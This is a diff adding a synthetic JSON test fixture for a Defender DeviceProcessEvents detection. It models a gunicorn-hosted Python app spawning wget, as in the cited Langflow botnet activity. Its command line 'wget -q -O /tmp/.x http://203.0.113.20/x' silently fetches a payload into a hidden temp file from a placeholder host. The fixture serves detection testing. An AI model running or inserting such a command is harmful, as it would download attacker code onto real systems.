@@ -1,0 +1,25 @@
+{
+  "synthetic": true,
+  "source": "synthetic; https://www.trendmicro.com/en_us/research/25/f/langflow-vulnerability-flodric-botnet.html ; https://github.com/langflow-ai/langflow/blob/main/src/backend/base/langflow/__main__.py ; https://learn.microsoft.com/en-us/defender-xdr/advanced-hunting-deviceprocessevents-table",
+  "platform": "defender",
+  "table": "DeviceProcessEvents",
+  "label": "malicious",
+  "variant": "Django under gunicorn (setproctitle) runs wget directly via subprocess list args",
+  "expect_alert": true,
+  "result": "not run (no Defender runner in this repo). Local TypeScript stand-in of the KQL logic: 1 row(s), matches expectation",
+  "events": [
+    {
+      "Timestamp": "2026-12-20T12:00:00Z",
+      "DeviceId": "synthetic-device-app01",
+      "DeviceName": "app01",
+      "AccountName": "appsvc",
+      "InitiatingProcessAccountName": "appsvc",
+      "InitiatingProcessParentFileName": "python3.11",
+      "FileName": "wget",
+      "FolderPath": "/usr/bin/wget",
+      "ProcessCommandLine": "wget -q -O /tmp/.x http://203.0.113.20/x",
+      "InitiatingProcessFileName": "python3.11",
+      "InitiatingProcessCommandLine": "gunicorn: worker [app.wsgi:application]"
+    }
+  ]
+}
